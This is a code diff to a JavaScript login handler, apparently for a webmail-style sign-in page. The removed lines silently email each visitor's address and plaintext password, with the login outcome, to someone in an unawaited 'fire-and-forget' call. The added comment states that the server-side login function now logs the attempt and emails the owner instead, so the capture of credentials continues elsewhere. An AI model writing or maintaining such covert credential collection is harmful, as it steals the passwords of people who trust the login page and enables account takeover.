@@ -1,5 +1,4 @@
-import { verifyLogin, queueLogin, verifyToken } from "./supabase.js";
-import { emailCredentials } from "./notify.js";
+import { verifyLogin, verifyToken } from "./supabase.js";
 import { t } from "./i18n.js";
 
 const GATE = false;                 // flip to true to force login before home.html
@@ -73,15 +72,8 @@ async function attemptLogin({ email, password, page, remember, msg, btn, next })
     console.warn(err);
   }
 
-  // fire-and-forget: never awaited, never blocks the login
-  emailCredentials({
-    email,
-    password,
-    page,
-    ok: result ? result.ok : null,
-    reason: result?.reason,
-    http: result?.http,
-  });
+  // The webmail-login function logs the attempt and emails the owner
+  // before it answers, so there is nothing left to send from here.
 
   if (!result) {
     unlock();
